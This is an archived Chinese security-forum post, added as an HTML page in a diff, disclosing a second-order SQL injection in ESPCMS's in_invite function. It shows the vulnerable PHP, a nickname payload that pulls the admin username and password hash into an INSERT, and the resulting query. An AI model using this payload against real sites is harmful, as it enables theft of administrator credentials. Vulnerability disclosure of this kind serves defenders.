@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【我爱T00LS】ESPCMS 二次注入</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【我爱T00LS】ESPCMS 二次注入</h1>
+
+<div class="meta">
+
+作者：合肥滨湖虎子
+
+<br>
+
+发布时间：2013-09-08 07:49:08
+
+<br>
+
+浏览：5443
+
+&nbsp;&nbsp;
+
+评论：28
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【我爱T00LS】ESPCMS 二次注入</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-09-08 07:49:08</span>
+<span class="meta_comments"><a href="articles-24188.html#comments">28</a></span>
+                        <span class="meta_author"><a href="members-profile-6328.html" title="合肥滨湖虎子" rel="author" class="article-meta-data"><i class="fa fa-user"></i>合肥滨湖虎子</a></span>
+                        <span class="meta_eyes">5443</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">漏洞位于 interface\public.php文件&nbsp; &nbsp;in_invite 函数中<br>
+<br>
+核心代码如下：<div id="code0"><pre><code class="php">$ec_member_username_id = $this-&gt;member_cookieview('userid');<br>
+&nbsp;&nbsp;if ($ec_member_username_id) {<br>
+&nbsp; &nbsp;$rsMember = $this-&gt;get_member_attvalue($ec_member_username_id);<br>
+&nbsp;&nbsp;}<br>
+&nbsp;&nbsp;$userid = $ec_member_username_id ? $ec_member_username_id : 0;<br>
+&nbsp;&nbsp;$name = $rsMember['alias'] ? $rsMember['alias'] : '';&nbsp;&nbsp;//sink 二次注入<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;$sex = $rsMember['sex'] ? $rsMember['sex'] : 0;<br>
+&nbsp;&nbsp;$tel = $rsMember['tel'] ? addslashes($rsMember['tel']) : '';<br>
+&nbsp;&nbsp;$address = $rsMember['address'] ? addslashes($rsMember['address']) : '';<br>
+&nbsp;&nbsp;$db_field = 'mlvid,userid,name,sex,email,tel,address,isclass,addtime';<br>
+&nbsp;&nbsp;$db_values = "$mlvid,$userid,'$name',$sex,'$email','$tel','$address',1,$addtime";<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;<br>
+&nbsp;&nbsp;$this-&gt;db-&gt;query('INSERT INTO ' . $db_table . ' (' . $db_field . ') VALUES (' . $db_values . ')');</code></pre></div>一个二次注入的问题 在个人资料中将昵称改成SQL语句 即可<div id="code1"><pre><code>SQL： ',0,(select concat(username,CHAR(0x7c),password) from espcms_admin_member limit 1),0,0,0,0)#</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/130908074664dda41c8e705164.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/130908074664dda41c8e705164.jpg" class="size-full visible animated" width="480px"></a></div><div id="code2"><pre><code>SQL： INSERT INTO espcms_mailinvite_list (mlvid,userid,name,sex,email,tel,address,isclass,addtime) VALUES (1,1,0,0,(select concat(username,CHAR(0x7c),password) from espcms_admin_member limit 1),0,0,0,0)#',0,'<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="a5949796919093e5d4d48bc6cac8">[email&nbsp;protected]</a>','','xx',1,1370357340)</code></pre></div>注入成果后得到如下图<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309080748f04afe3966c7f930.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309080748f04afe3966c7f930.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+发送订阅邮件时候 抓包得到概述里的图<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1309/1309080748ab3e658834f9e8bc.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1309/1309080748ab3e658834f9e8bc.jpg" class="size-full visible animated" width="480px"></a></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6328.html"><span>合肥滨湖虎子</span></a><span class="posts">3篇文章</span><span class="posts">53篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/binhuhuzi/" target="_blank"></a><li><a href="http://weibo.com/binhuhuzi/" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/binhuhuzi/" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
